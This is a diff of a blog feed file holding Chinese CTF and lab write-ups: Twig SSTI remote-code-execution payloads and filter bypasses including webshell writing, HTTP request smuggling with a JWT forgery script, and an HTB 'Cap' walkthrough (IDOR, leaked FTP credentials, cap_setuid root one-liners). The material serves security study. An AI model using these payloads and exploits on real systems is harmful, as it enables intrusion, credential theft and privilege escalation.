+漏洞利用关键发现：Cookie 注入点通过抓包发现，用户提交的用户名被存储在 Cookie 的 user 字段中：当携带该 Cookie 再次访问 flag.php 时，服务端会将 Cookie 值传入 Twig 模板渲染。
+错误做法直接通过表单提交 Twig RCE payload 会失败，因为 _self 对象在表单处理流程中不可用，抛出异常并被服务端捕获（显示 “What do you want to do?!”）。
+正确利用流程在bp抓的包中的cookie中，将user字段替换为Twig RCE payload
+成功拿到 Flag：Twig SSTI 原理解析registerUndefinedFilterCallback 原理Twig 的 registerUndefinedFilterCallback 方法允许注册一个回调函数，当模板中使用未定义的过滤器时，Twig 会调用这个回调。通过将其设置为 exec，然后调用一个不存在的过滤器（实际是命令），即可实现任意命令执行。
+&#123;&#123;_self.env.registerUndefinedFilterCallback(&quot;exec&quot;)&#125;&#125;&#123;&#123;_self.env.getFilter(&quot;cat /flag&quot;)&#125;&#125;
+执行流程：
+
+_self — 当前模板实例
+_self.env — Twig Environment 对象
+registerUndefinedFilterCallback(&quot;exec&quot;) — 注册 exec 函数作为未定义过滤器的回调
+getFilter(&quot;cat /flag&quot;) — 获取名为 cat /flag 的过滤器，触发回调执行 exec(&quot;cat /flag&quot;)
 
 
-TE.CL
-信 TE
-信 CL
-后端按 CL 只读一部分，剩余的成走私请求
+常见绕过方式1. setLoader + getLoader 绕过除了 registerUndefinedFilterCallback，还可以利用 setLoader 方法替换模板加载器为 system，然后通过 getLoader 触发命令执行：
+&#123;&#123;_self.env.setLoader(&quot;system&quot;)&#125;&#125;&#123;&#123;_self.env.getLoader(&quot;ls&quot;)&#125;&#125;
 
+setLoader 原本用于设置模板加载器，这里被替换为了命令执行函数。getLoader 调用时会执行传入的命令。
+2. 关键字过滤绕过字符串拼接绕过 _self 过滤&#123;% set a = &quot;s&quot;~&quot;elf&quot; %&#125;&#123;&#123;attribute(_context, a).env.registerUndefinedFilterCallback(&quot;exec&quot;)&#125;&#125;&#123;&#123;attribute(_context, a).env.getFilter(&quot;id&quot;)&#125;&#125;
 
-TE.TE
-对 TE 头解析不同
-同左
-头混淆（空格&#x2F;大小写&#x2F;重复），一边认为有 TE 一边认为没有
+双引号&#x2F;单引号互换&#123;&#123;_self.env.registerUndefinedFilterCallback(&#x27;system&#x27;)&#125;&#125;&#123;&#123;_self.env.getFilter(&#x27;id&#x27;)&#125;&#125;
 
+命令中的空格绕过&#123;&#123;_self.env.registerUndefinedFilterCallback(&quot;system&quot;)&#125;&#125;&#123;&#123;_self.env.getFilter(&quot;cat$&#123;IFS&#125;/flag&quot;)&#125;&#125;
 
-危害：绕过前端 ACL（前端拦截的路径走私直达后端）、劫持其他用户的请求&#x2F;响应、缓存投毒等。本题考的就是第一条：/flag1 /flag2 被前端巡逻队拦截（直接访问 403 逮捕页），走私绕过它。
-二.题目侦察浏览器抓包逛一遍站点，拿到地图：
+函数名编码绕过&#123;&#123;_self.env.registerUndefinedFilterCallback(&quot;\x65\x78\x65\x63&quot;)&#125;&#125;&#123;&#123;_self.env.getFilter(&quot;cat /flag&quot;)&#125;&#125;
 
-/ 黑市主页：暗示 /hint 有引路人
-/hint：给了一张 guest JWT 和一张候选密钥表
-/stage1 黑商1：“先让柜台只看货箱长度，再让后仓按分块清点。目标货物：&#x2F;flag1 记得带上能证明你是高级买家的票据。” → CL.TE 提示
-/stage2 黑商2：“冒号前多了一粒灰……Transfer-Encoding 后的空隙，可能就是黑市小巷” → TE.TE 提示
-/flag1 /flag2：直接 GET → 403 逮捕页（”你已因尝试获取flag被逮捕！”）
+3. 替换 RCE 函数名当 exec 或 system 被禁用时，尝试其他命令执行函数：
+&#123;&#123;_self.env.registerUndefinedFilterCallback(&quot;passthru&quot;)&#125;&#125;&#123;&#123;_self.env.getFilter(&quot;cat /flag&quot;)&#125;&#125;
 
-/hint 给出的关键信息：
-guest JWT:eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0cmF2ZWxlciIsInJvbGUiOiJndWVzdCIsInNjb3BlIjoicmVhZCJ9.CG6d0k62ZfRAcq9kdqz3TQIZ6irniRCrQLyqh9WbnM8payload: &#123;&quot;sub&quot;:&quot;traveler&quot;,&quot;role&quot;:&quot;guest&quot;,&quot;scope&quot;:&quot;read&quot;&#125;候选密钥（印章油墨）: MoeCTF / xdu / xidian / xdsec / L / welcome / happy / fish提示：高级买家的票据写着 role=admin，交易范围必须盖成 scope=flags
+其他可用函数：shell_exec、popen、proc_open、pcntl_exec、system、exec、passthru
+4. 文件读取代替命令执行如果命令执行函数全部被禁用，可以使用文件读取函数：
+&#123;&#123;_self.env.registerUndefinedFilterCallback(&quot;file_get_contents&quot;)&#125;&#125;&#123;&#123;_self.env.getFilter(&quot;/flag&quot;)&#125;&#125;
 
-三.前置：JWT弱密钥爆破与伪造HS256 对称签名，密钥就在 8 个候选词里。脚本逐词验签：
-import hmac, hashlib, base64, jsonb64e = lambda b: base64.urlsafe_b64encode(b).rstrip(b&quot;=&quot;).decode()header  = &quot;eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9&quot;payload = &quot;eyJzdWIiOiJ0cmF2ZWxlciIsInJvbGUiOiJndWVzdCIsInNjb3BlIjoicmVhZCJ9&quot;sig     = &quot;CG6d0k62ZfRAcq9kdqz3TQIZ6irniRCrQLyqh9WbnM8&quot;words   = [&quot;MoeCTF&quot;,&quot;xdu&quot;,&quot;xidian&quot;,&quot;xdsec&quot;,&quot;L&quot;,&quot;welcome&quot;,&quot;happy&quot;,&quot;fish&quot;]for w in words:    if b64e(hmac.new(w.encode(), f&quot;&#123;header&#125;.&#123;payload&#125;&quot;.encode(), hashlib.sha256).digest()) == sig:        print(&quot;[+] secret =&quot;, w)   # -&gt; fish        break# 伪造 admin 票据：只改 payload，用同一个密钥重新签名p = b64e(json.dumps(&#123;&quot;sub&quot;:&quot;traveler&quot;,&quot;role&quot;:&quot;admin&quot;,&quot;scope&quot;:&quot;flags&quot;&#125;, separators=(&quot;,&quot;,&quot;:&quot;)).encode())new_jwt = f&quot;&#123;header&#125;.&#123;p&#125;.&quot; + b64e(hmac.new(b&quot;fish&quot;, f&quot;&#123;header&#125;.&#123;p&#125;&quot;.encode(), hashlib.sha256).digest())print(new_jwt)
+或者直接通过 map 过滤器：
+&#123;&#123;[&quot;/flag&quot;]|map(&quot;file_get_contents&quot;)|join(&quot;,&quot;)&#125;&#125;
 
-得到 admin 票据（后面全程用它）：
-eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0cmF2ZWxlciIsInJvbGUiOiJhZG1pbiIsInNjb3BlIjoiZmxhZ3MifQ.EQmuoZNLf5aUF-WJ1MdjUFZJgPilOkgJRjXawdvIooI
+5. 写 Webshell&#123;&#123;_self.env.registerUndefinedFilterCallback(&quot;file_put_contents&quot;)&#125;&#125;&#123;&#123;_self.env.getFilter(&quot;/var/www/html/shell.php&quot;)&#125;&#125;
 
-四.Stage1：CL.TE 走私1.构造走私报文浏览器随便抓一个 /stage1 的包 Send to Repeater，改成如下结构：
-POST / HTTP/1.1Host: 192.168.43.33:3280Content-Type: application/x-www-form-urlencodedContent-Length: 230Transfer-Encoding: chunked0GET /flag1 HTTP/1.1Host: 192.168.43.33:3280Authorization: Bearer &lt;admin JWT&gt;
-
-要点（bp 里操作）：
-
-方法改 POST，路径随意（/ /stage1 都行）
-同时保留 Content-Length 和 Transfer-Encoding: chunked 两个头
-body 先写一个 chunked 终止块：0 + 空行（实际字节是 0\r\n\r\n）
-终止块后面紧跟走私请求：请求行 + Host + Authorization: Bearer &lt;JWT&gt; + 结束空行
-bp 的 Repeater 默认勾着 Update Content-Length，Send 时会自动把外层 CL 重算成 body 总字节数——这个一定要开着，手数必错（后面有血泪教训）
-
-原理：前端（柜台）信 CL，把整个 body（终止块+走私请求，230 字节）当作数据整体转发；后端（后仓）信 TE，读到 0\r\n\r\n 认为第一个请求结束，剩下的字节就是它视角里的下一个请求——绕过了前端对 /flag1 的拦截。
-2.单级走私 → 还是403Send 之后拿到第二个响应，却是 403。这里踩了几个坑，每个坑的”验尸”过程比结果更有复习价值：
-坑一：没有 TE 头 → 服务器挂死只写 Content-Length: 999 不写 Transfer-Encoding，走私根本不发生：后端老老实实等 999 字节 body，实际只发了 230，连接直接超时无响应。CL+TE 同时存在才是走私开关。
-坑二：JWT 断行 → 「票据无效」从浏览器复制 JWT 时被折成三行：
-Authorization: BearereyJhbGciOiJIUzI1NiIsInR5cCI6...EQmuoZNLf5aUF-WJ1MdjUFZJgPilOkgJRjXawdvIooI
-
-HTTP 头的值不允许裸换行。走私请求到达后端验票失败，返回 403 标题是「票据无效」的页面。注意这和「你已因尝试获取flag被逮捕」是两个不同的 403——这两种 403 页面是本题最重要的 oracle：出现”票据无效”说明走私通道已通、票据没被读对；出现”逮捕”说明走私结构本身没过关。
-坑三：走私深度不够JWT 完整一行了，单级走私还是 403「逮捕」。这道题（旧实例）要求”隐秘的小道”&#x3D; 多级走私：走私出去的请求自己又是一个 CL+TE 矛盾请求，再走私一层，第二级才到达真正验票的后仓。
-3.多级走私 → flag1在单级外面再套一层，即”走私请求 &#x3D; POST &#x2F;stage1 且自带 CL+TE 矛盾”：
-POST / HTTP/1.1Host: 192.168.43.33:3280Content-Length: 330Transfer-Encoding: chunked0POST /stage1 HTTP/1.1Host: 192.168.43.33:3280Content-Length: 225Transfer-Encoding: chunked0GET /flag1 HTTP/1.1Host: 192.168.43.33:3280Authorization: Bearer &lt;admin JWT&gt;
-
-同一个连接后面再跟一个正常请求（走私请求的响应会顶到它的响应位），Send：
-HTTP/1.1 200 OK        ← 外层 POST / 的响应HTTP/1.1 200 OK        ← 一级走私 POST /stage1 的响应HTTP/1.1 200 OKContent-Length: 27Content-Type: text/plainflag1: moectf&#123;Y0u_have_m4r    ← 二级走私的响应！HTTP/1.1 200 OK        ← 跟随请求的响应
-
-
-4.插叙：Content-Length 到底从哪开始数手搓走私死得最惨的就是 CL。规则一句话：CL &#x3D; 从请求头结束空行之后的第一个字节，到报文最后一个字节。头部分（含 CL 行自己、含头部结束空行）一个字节都不算。
-以上面单级走私为例，body 的字节构成：
- 3   0\r\n                              终止块大小行 2   \r\n                               终止块结束空行21   GET /flag1 HTTP/1.1\r\n26   Host: 192.168.43.33:3280\r\n170  Authorization:Bearer &lt;JWT&gt;\r\n     JWT 有 147 字符24   Connection: keep-alive\r\n 2   \r\n                               走私请求结束空行───248  Content-Length 应填的值
-
-血泪点：
-
-\r\n 是 2 字节不是 1，每行末尾都有
-走私请求最后的空行也算在 CL 里，漏了正好差 2
-CL 大了 → 后端等数据挂起无响应；CL 小了 → 走私请求被拦腰截断
-手数 JWT&#x2F;Host 行极容易错（我手算 145，实际 147），永远让程序算或让 bp 的 Update Content-Length 代劳
-
-五.Stage2：TE.TE 头混淆走私黑商2 的暗号：“两边都认识 TE 的名号，可他们读招牌的脾气不同。让前门觉得这不是那张招牌，让后门照常按 TE 的规矩收货。” —— 经典 TE.TE。
-「冒号前多了一粒灰」：把 TE 头写成冒号前带空格的非法形式：
-POST /stage2 HTTP/1.1Host: 192.168.43.33:3280Content-Length: 230Transfer-Encoding : chunked                ↑ 冒号前这个空格就是&quot;黑市小巷&quot;0GET /flag2 HTTP/1.1Host: 192.168.43.33:3280Authorization: Bearer &lt;admin JWT&gt;
-
-严格解析的前端认为 Transfer-Encoding （带尾空格的头名）不是 TE 头，于是按 CL 读 body 转发；宽松解析的后端仍然认它是 TE，按 chunked 清点——走私成立。这里有两个实例相关的坑：
-
-外层路径要发 POST /stage2（发 POST / 不触发这个走私分支，直接变成普通请求）
-标准写法 Transfer-Encoding: chunked 反而 403（前端也认了，走的是 Stage1 的拦截逻辑）
-
-Send，第二个响应：
-flag2: 3d_http_5mu6g1!n6
-
-六.拼合与总结flag1: moectf&#123;Y0u_have_m4rflag2: 3d_http_5mu6g1!n6&#125;拼合 → moectf&#123;Y0u_have_m4r3d_http_5mu6g1!n6&#125;
-
-（Y0u_have_m4r3d_http_5mu6g1!n6 &#x3D; “You have mastered http smuggling”）
-复习清单：
-
-走私开关 &#x3D; Content-Length + Transfer-Encoding 同时存在的矛盾；只写 CL 就是被当普通请求处理
-CL 计数起点 &#x3D; 头部结束空行之后；\r\n 算 2 字节；走私请求末尾空行要算；交给 bp 的 Update Content-Length
-JWT 必须完整一行；走私请求的结束 \r\n\r\n 不能丢（少了走私数据会被丢弃）
-票据只走 Authorization: Bearer，Cookie 后端根本不读
-两种 403 是诊断 oracle：「逮捕」&#x3D; 走私结构没过，「票据无效」&#x3D; 通道通了票没传对
-动态靶机会重部署，走私深度（单级&#x2F;多级）、触发路径（POST &#x2F; 还是 POST &#x2F;stage2）都可能变，先小步探测再上完整 payload
-TE.TE 常见混淆位：冒号前空格、冒号后 tab、值大小写、值前后空格——逐个试，看哪边”不认识”
-
-参考与延伸
-PortSwigger Web Security Academy - HTTP request smuggling（bp 官方教程，全套实验强烈推荐）
-RFC 9112 §6（Message Body 的 CL&#x2F;TE 处理规则）
 
 ]]></content>
       <tags>
-        <tag>JWT</tag>
-        <tag>HTTP请求走私</tag>
+        <tag>解题wp</tag>
+        <tag>SSTI注入</tag>
+        <tag>cookie</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>HTB Cap：IDOR 抓包泄露凭据 + cap_setuid 提权</title>
+    <url>/2026/11/30/HTB-Cap-IDOR%E6%8A%93%E5%8C%85%E6%B3%84%E9%9C%B2%E5%87%AD%E6%8D%AE%E5%88%B0cap_setuid%E6%8F%90%E6%9D%83/</url>
+    <content><![CDATA[
+0. 攻击链全貌21/tcp  vsftpd 3.0.3          ← 无 chroot，能逛全盘22/tcp  OpenSSH 8.2p180/tcp  Gunicorn (Flask)      ← Security Dashboard  └─ /capture 触发 5 秒抓包，302 到 /data/&#123;id&#125;        └─ /download/&#123;id&#125; 无归属校验（IDOR）              └─ id=0 是固化的历史快照，2021-05-14 的 FTP 会话                    └─ Wireshark 过滤 ftp，帧 40 读出 nathan:Buck3tH4TF0RM3!                          ├─ FTP 登入 → get user.txt        ← user flag                          └─ 同口令 SSH 登入 → getcap -r /                                └─ python3.8 = cap_setuid                                      └─ os.setuid(0) → root.txt   ← root flag
+
+
+1. 信息收集1.1 全端口扫描nmap -sC -sV -p- --min-rate 2000 10.129.222.161 -oN allports.txt
+
+21/tcp open  ftp     vsftpd 3.0.322/tcp open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.280/tcp open  http    Gunicorn|_http-title: Security Dashboard
+
+这里有个坑：靶机刚启动时有约 15 秒不可达窗口（ping 丢包、80 时通时不通）。别把它当成网络问题去反复调 VPN，等一会儿再扫。
+1.2 版本信息解读
+
+
+服务
+版本
+判断
+
+
+
+vsftpd
+3.0.3
+不是 2.3.4，没有笑脸后门。但要单独测匿名登录和无 chroot
+
+
+OpenSSH
+8.2p1 Ubuntu
+Ubuntu 20.04 标配，无已知可直接打的洞。但有口令就能进
+
+
+Gunicorn
+—
+Python Flask 应用，重点打这里
+
+
+1.3 Web 首页：先摸清菜单浏览器打开：
+http://10.129.222.161/
+
+Gunicorn 提供的 Bootstrap dashboard，标题 Security Dashboard，左侧三个菜单：
+
+
+
+菜单
+路径
+干什么
+
+
+
+Security Snapshot (5 Second PCAP + Analysis)
+/capture
+抓 5 秒包，然后 302 到 /data/{id}
+
+
+IP Config
+/ip
+回显 ip a
+
+
+Network Status
+/netstat
+回显 netstat
+
+
+这三个功能里，只有 /capture 值得深挖——因为它落盘文件，而文件通常用自增 id 命名。
+
+一个容易自己给自己挖坑的点：Flask 的路由是显式注册的（@app.route(&#39;/&#39;)），不是 nginx 那种”按目录找 index.html”的静态服务器。所以手动在地址栏后面加 /index.html 会拿到 404，那不是站点有问题，是你把静态服务器的经验套到动态路由上了。
+
+
+2. IDOR：把别人的抓包下下来2.1 点一次 Security Snapshot，看它跳到哪点左侧第一个菜单 Security Snapshot (5 Second PCAP + Analysis)，页面等 5 秒左右，然后地址栏自己变成了：
+http://10.129.222.161/data/1
+
+这个 1 是重点——它是”第 2 个”快照（编号从 0 开始）。也就是说服务器上至少有 id=0 这一份，而我从没点过第一次。
+/data/{id} 这个页面上有刚才那次抓包的摘要（总包数、协议分布），也给了原始文件的下载入口：
+http://10.129.222.161/download/&#123;id&#125;
+
+页面只让你看当前这一个 id，但 URL 里的数字是可以自己改的。 这就是后面所有事情的起点。
+2.2 手动枚举 id下载文件：看谁能下、谁有多大
+
+
+地址栏
+存下的文件名
+大小
+判断
+
+
+
+/download/0
+0.pcap
+9.7 KB
+✅ 唯一有实质内容的
+
+
+/download/1
+1.pcap
+24 B
+❌ 空包（只有 pcap 全局头，一个包都没抓到）
+
+
+/download/2
+2.pcap
+883 B
+❌ 只抓到了我自己访问 /capture 的那几个请求
+
+
+/download/3
+3.pcap
+975 B
+❌ 同上
+
+
+/download/4
+4.pcap
+约 1 KB
+❌ 同上
+
+
+判定逻辑，三条就够：
+
+id 是自增的，每点一次 /capture 就多一个文件。所以”能下几个”取决于你点了多少次，不是固定的——1 以后的全是我自己制造出来的。
+编号最小 + 文件最大 &#x3D; 出题人埋的线索。id=0 是 9.7 KB，id=1 只有 24 字节，差了 400 倍，根本不用犹豫。
+24 字节是 pcap 的理论最小值——只有 24 字节全局头，incl_len 一个都没有。看到这个大小就知道是空文件，不用打开。
+
+2.3 确认 id&#x3D;0 是固化的 fixture0.pcap 有个特点值得验证：它不是这次抓的。
+隔了一段时间再访问一次 /download/0，浏览器又存了一个 0 (1).pcap。两个文件做哈希：
+ebc07d9488a2a6fed5465bd7e45b85646a5b18e3e336122769b3b2b7baca9b0e  0.pcapebc07d9488a2a6fed5465bd7e45b85646a5b18e3e336122769b3b2b7baca9b0e  0 (1).pcap
+
+一字不差。 说明 id=0 是打包镜像时就放进去的固定文件，不是运行时生成的——出题人故意留了一份”历史泄露”让人捡。
+这就是 IDOR 的教科书形态：/download/{id} 只按数字取文件，不校验这个文件属不属于当前会话、不要求登录。任何人只要猜到数字，就能下载别人的抓包。
+
+这里再回到”为什么能一路点到 id&#x3D;0”：因为下载接口不校验归属。如果它做了归属检查，我改数字只会拿到 403；正是因为它无条件按数字取文件，id=0 这份”别人（2021 年那次会话）的抓包”才会落到我手里。
+
+
+3. 分析 pcap：从 72 个包里捞出凭据3.1 双击 0.pcap，先看协议分布0.pcap 直接双击，系统默认关联到 Wireshark。打开后先别急着滚动找密码，先看这份包里到底有什么协议：
+统计 → 协议分级   (Statistics → Protocol Hierarchy)
+
+Frame            72  ──────────────────────────────  Linux cooked capture    Internet Protocol Version 4      Transmission Control Protocol        HTTP        6 帧   4184 字节        FTP        25 帧   2017 字节   ← 25 帧 FTP，这就是信号
+
+这一步就是”怎么知道凭据在哪”的答案：看到 FTP 出现 25 次。FTP 是明文协议，USER &#x2F; PASS 命令本身就带着口令。看到明文认证协议，直接去翻它。
+反过来，如果这里全是 TLS，那就要换思路（TLS 解密、SSLKEYLOGFILE、RSA 私钥），不会去 strings。
+3.2 从ftp包里查找用户名和密码ctrl+F 输入 ftp，搜索：
+ftp
+
+回车。左边的 72 个包立刻只剩 25 个，全是 FTP 的请求和应答：一个个查看包的信息
+
+
+3.3 再顺手确认一遍：Follow TCP Stream帧列表上只能看到”哪一句”，想看”整段对话”——右键任意 FTP 包 → Follow → TCP Stream（跟随 → TCP 流）。
+弹出来的窗口是把整条 FTP 会话按时间顺序拼起来，左边红色是我发的，右边蓝色是服务器回的：
+220 (vsFTPd 3.0.3)USER nathan331 Please specify the password.PASS Buck3tH4TF0RM3!230 Login successful.SYST215 UNIX Type: L8
+
+这一步的价值不是”再看一遍密码”，而是确认上下文：
+
+
+
+看到什么
+说明什么
+
+
+
+220 (vsFTPd 3.0.3)
+对面的服务端版本，和 nmap 扫到的一致
+
+
+USER nathan → 331 → PASS ... → 230
+这是一次完整成功的登录，不是失败的尝试。所以这口令大概率还有效
+
+
+230 Login successful.
+关键分水岭。530 才是失败
+
+
+整段没有任何 AUTH TLS &#x2F; PROT P
+全程明文，所以 Wireshark 能直接读出密码
+
+
+顺带一个通用手法：任何明文协议（FTP &#x2F; Telnet &#x2F; HTTP Basic &#x2F; POP3 &#x2F; IMAP &#x2F; SMTP）都可以这样一条流看全。反过来，如果这条流里出现 AUTH TLS，后面的内容就是加密的，Follow Stream 也只会显示乱码。
+
+4. 凭据复用：FTP 和 SSH 登入4.1 FTP 登入拿 user.txtpcap 里读到的口令，第一件事是拿去试这台机器上开着的其他服务——21 端口就是 FTP，直接登。
+客户端用哪个都行：命令行 ftp 10.129.222.161，或者 FileZilla 填 10.129.222.161:21，用户 nathan、口令 Buck3tH4TF0RM3!。
+230 Login successful.pwd        →  257 &quot;/home/nathan&quot; is the current directoryls         →  -r--------  1 1001 1001  33 Nov 30 11:37 user.txtget user.txt  →  226 Transfer complete.
+
+为什么先试 FTP 而不是直接 SSH：因为这台机器上只有这两个服务，而 FTP 是明文、能 ls、能直接看到文件名。先用能”看”的服务摸清目录，再用能”进”的服务拿 shell，顺序上更省事。
+4.2 顺手测一下这个 vsftpd 的边界（很有教学价值）ftp&gt; cd /            # 成功！250 Directory successfully changed.ftp&gt; cd /etc         # 也成功！ftp&gt; get passwd      # 成功，1876 字节ftp&gt; get shadow      # 550 Failed to open file.ftp&gt; get /root/root.txt   # 550 Permission denied.
+
+这个 vsftpd 没有 chroot。从 root 侧读配置确认：
+listen=NOlisten_ipv6=YESanonymous_enable=NOlocal_enable=YES# ← 没有 chroot_local_user=YES，也没有 write_enable=YES
+
+vsftpd 默认不做 chroot，而 Ubuntu 官方 vsftpd.conf 默认是带 chroot_local_user=YES 的——这个配置被精简掉了。
+“能逛 ≠ 能读 ≠ 能写”，三层限制叠在一起：
+
+
+
+层
+限制
+本题表现
+
+
+
+协议层
+服务端编了哪些命令
+全给了（HELP 能看到 40 多个）
+
+
+配置层
+write_enable &#x2F; chroot_local_user
+只给读，没 chroot
+
+
+文件系统层
+Linux 权限位
+挡住 shadow &#x2F; root.txt
+
+
+实测的读写边界：
+
+
+
+路径
+权限
+FTP 能否读
+
+
+
+/etc/passwd
+644 root:root
+✅ 1876 字节
+
+
+/etc/vsftpd.conf
+644
+✅ 5850 字节
+
+
+/etc/crontab
+644
+✅ 1042 字节
+
+
+/etc/shadow
+640 root:shadow
+❌ 550
+
+
+/root/root.txt
+600 root
+❌ 550
+
+
+/var/log/auth.log
+640 syslog:adm
+❌ 550
+
+
+/home/nathan/user.txt
+400 nathan
+✅ 33 字节
+
+
+判据公式：
+FTP 能读 = 文件对「登录用户所在组或 other」有 r 位
+
+写操作全挂：
+ftp&gt; put /tmp/up.txt up.txt550 Permission denied.ftp&gt; quote SITE CHMOD 777 up.txt500 Unknown SITE command.
+
+原因是 write_enable=NO（vsftpd 编译默认值），所有 STOR&#x2F;DELE&#x2F;RNFR&#x2F;MKD 在协议层就被拒，根本走不到文件系统检查。
+
+这题的设计很聪明：留了”无 chroot”让你能 get /etc/passwd，制造”能读系统文件”的错觉；但 write_enable=NO 卡死了”传 cron 脚本提权”这条路，/etc/shadow 和 /root/ 被权限位挡住。能逛不等于能提权。
+
+4.3 同口令登 SSHsshpass -p &#x27;Buck3tH4TF0RM3!&#x27; ssh nathan@10.129.222.161
+
+# 登录成功nathan@cap:~$
+
+用户 flag：
+cat user.txt# cb8e2a0c5542110f1bf1d6f7dea485b4
+
+
+5. 提权：getcap 找到隐形的 SUID5.1 先走完”成本最低的七步”拿到 shell 后先优先尝试的查找的顺序：阶段 0（让shell持久化）：先确认是不是真 tty（不是就升级，否则 sudo 会误报）
+ttypython3 -c &#x27;import pty; pty.spawn(&quot;/bin/bash&quot;)&#x27;
+阶段 1：尝试查看一些关键信息
+实测结果：
+
+
+
+检查
+输出
+结论
+
+
+
+id
+uid=1001(nathan) gid=1001(nathan) groups=1001(nathan)
+❌ 一个特权组都没有
+
+
+sudo -l
+sudo: a password is required（Sudo 1.8.31）
+⚠️ 有 CVE-2021-3156 但要密码，成本高
+
+
+ls -la ~
+.bash_history -&gt; /dev/null、.viminfo -&gt; /dev/null
+❌ 出题人刻意屏蔽
+
+
+uname -a
+5.4.0-80-generic &#x2F; Ubuntu 20.04.2
+⚠️ 有内核 CVE，成本高
+
+
+head -1 /proc/kallsyms
+0000000000000000
+⚠️ kptr_restrict 生效，内核 exploit 前置条件缺
+
+
+find / -perm -4000
+全是 Ubuntu 默认 + snap 重复
+❌ 无异常
+
+
+crontab -l
+no crontab for nathan
+❌
+
+
+ss -tln
+只有 21&#x2F;22&#x2F;80&#x2F;53
+❌ 无内网服务
+
+
+.bash_history 被 root 做成指向 /dev/null 的软链，这是明确信号：不用在历史命令里浪费时间了。
+find -perm -4000 扫出 40 多个文件，实际只有 17 个不同的——后面全是 /snap/core18/xxxx/usr/bin/mount 这类 snap 包里的副本。
+find / -perm -4000 -type f 2&gt;/dev/null | grep -v &#x27;/snap/&#x27;
+
+5.2 关键一步：getcapgetcap -r / 2&gt;/dev/null
+
+/usr/bin/python3.8 = cap_setuid,cap_net_bind_service+eip     ← 唯一的异常/usr/bin/ping = cap_net_raw+ep                               ← Ubuntu 默认/usr/bin/traceroute6.iputils = cap_net_raw+ep                ← 默认/usr/bin/mtr-packet = cap_net_raw+ep                         ← 默认/usr/lib/.../gst-ptp-helper = cap_net_bind_service,cap_net_admin+ep   ← 默认
+
+判定方法是”功能匹配”：
+ping 要发原始包       → cap_net_raw 合理traceroute 要 raw     → cap_net_raw 合理mtr-packet 要 raw     → cap_net_raw 合理gst-ptp-helper 要绑时钟 → cap_net_bind_service 合理python3.8 要 setuid？  → 完全不合理 ← 这就是洞
+
+为什么必须写 2&gt;/dev/null：-r / 会钻进 /sys、/proc，那些文件不支持 xattr，实测会刷 3058 行 报错：
+Failed to get capabilities of file `/sys/kernel/security/integrity/evm/evm&#x27; (Operation not supported)...
+
+5.3 capability 是什么：把 root 切成 40 块传统 Unix 权限是全有或全无。痛点很明显：一个程序只想 bind 80 端口，你就得给它 root，于是它顺便也能改 /etc/shadow 了。
+Linux capability 把 root 特权切成 40 多个独立小块：
+
+
+
+capability
+能干什么
+危险度
+
+
+
+cap_setuid
+切到任意 uid，包括 0
+🔴 直接 root
+
+
+cap_setgid
+切到任意 gid
+🔴
+
+
+cap_dac_override
+无视文件读写执行权限位
+🔴 能读 shadow
+
+
+cap_chown &#x2F; cap_fowner
+改文件 owner &#x2F; 绕过改权限限制
+🔴
+
+
+cap_sys_admin
+挂载、命名空间
+🔴 万能
+
+
+cap_sys_ptrace
+ptrace 任意进程注入
+🔴
+
+
+cap_net_raw
+原始 socket（ping 用）
+🟢 通常无害
+
+
+cap_net_bind_service
+bind 1024 以下端口
+🟢
+
+
+cap_net_admin
+改网卡&#x2F;路由&#x2F;iptables
+🟠
+
+
++eip 后缀的三组位：
+
+
+
+字母
+含义
+
+
+
+e（effective）
+执行时立即生效，程序不需要配合 ← 最关键
+
+
+i（inheritable）
+能通过 execve 传给子进程
+
+
+p（permitted）
+允许集合，进程可自己提到 effective
+
+
+只有 +e 才意味着”一启动就带着这个特权在跑”。
+5.4 capability vs SUID：为什么 ls -l 看不见
+
+
+
+SUID
+file capability
+
+
+
+存哪
+权限位（-rwsr-xr-x 的 s）
+xattr security.capability
+
+
+粒度
+全有（整个 root 身份）
+单项特权
+
+
+怎么查
+find / -perm -4000
+getcap -r /
+
+
+怎么设
+chmod u+s
+setcap cap_setuid+ep /path
+
+
+ls -l 可见？
+✅ 有 s
+❌ 完全看不见
+
+
+ls -l /usr/bin/python3.8# -rwxr-xr-x 1 root root 5486384 Jan 27  2021 /usr/bin/python3.8# ↑ 跟普通文件一模一样
+
+这就是 getcap 存在的理由：它是”隐形 SUID”。 SUID 扫完是空的、或者全是默认值，下一步立刻就该跑 getcap。
+还有一个容易搞错的点：
+ls -l /usr/bin/python3# lrwxrwxrwx 1 root root 9 Mar 13  2020 /usr/bin/python3 -&gt; python3.8getcap /usr/bin/python3        # 无输出（软链本身没有 xattr）getcap /usr/bin/python3.8      # = cap_setuid,cap_net_bind_service+eip
+
+但通过软链执行照样拿到 capability：
+python3 -c &#x27;import os; os.setuid(0); print(os.getuid())&#x27;# 0
+
+因为 capability 挂在目标 inode 上。不能因为 getcap /usr/bin/python3 没输出就认为安全。
+5.5 利用：一行python3.8 -c &#x27;import os; os.setuid(0); os.system(&quot;/bin/bash&quot;)&#x27;
+
+非交互版：
+python3.8 -c &#x27;import os; os.setuid(0); print(&quot;uid=&quot;, os.getuid()); print(open(&quot;/root/root.txt&quot;).read())&#x27;
+
+uid= 0fa4bf388517b701aa511b2946a8833e7
+
+root flag 到手。
+5.6 常见的模式和模板任何能执行代码的解释器 + cap_setuid &#x3D; root：
+# Pythonpython3 -c &#x27;import os; os.setuid(0); os.system(&quot;/bin/bash&quot;)&#x27;# Perlperl -e &#x27;use POSIX; POSIX::setuid(0); exec &quot;/bin/bash&quot;;&#x27;# Rubyruby -e &#x27;Process::Sys.setuid(0); exec &quot;/bin/bash&quot;&#x27;# PHPphp -r &#x27;posix_setuid(0); system(&quot;/bin/bash&quot;);&#x27;# Nodenode -e &#x27;process.setuid(0); require(&quot;child_process&quot;).execSync(&quot;/bin/bash&quot;,&#123;stdio:&quot;inherit&quot;&#125;)&#x27;
+
+推广到其他危险 capability：
+
+
+
+capability 挂在
+怎么用
+
+
+
+cap_setuid + 任何解释器&#x2F;shell
+os.setuid(0) 一行 root
+
+
+cap_setuid + nmap &#x2F; gdb
+--script &#x2F; -ex 执行代码
+
+
+cap_dac_override + tar&#x2F;cp&#x2F;vim
+直接读 /etc/shadow
+
+
+cap_setgid + 解释器
+os.setgid(0) 后读 group 可读的文件
+
+
